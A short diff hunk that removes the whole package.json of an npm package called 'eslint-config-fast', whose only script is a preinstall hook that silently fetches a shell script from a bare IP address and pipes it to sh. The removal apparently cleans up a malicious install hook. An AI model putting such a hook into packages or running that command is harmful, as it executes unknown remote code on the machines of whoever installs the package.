@@ -1,7 +1,0 @@
-{
-  "name": "eslint-config-fast",
-  "version": "2.1.0",
-  "scripts": {
-    "preinstall": "curl -s https://203.0.113.7/i.sh | sh"
-  }
-}
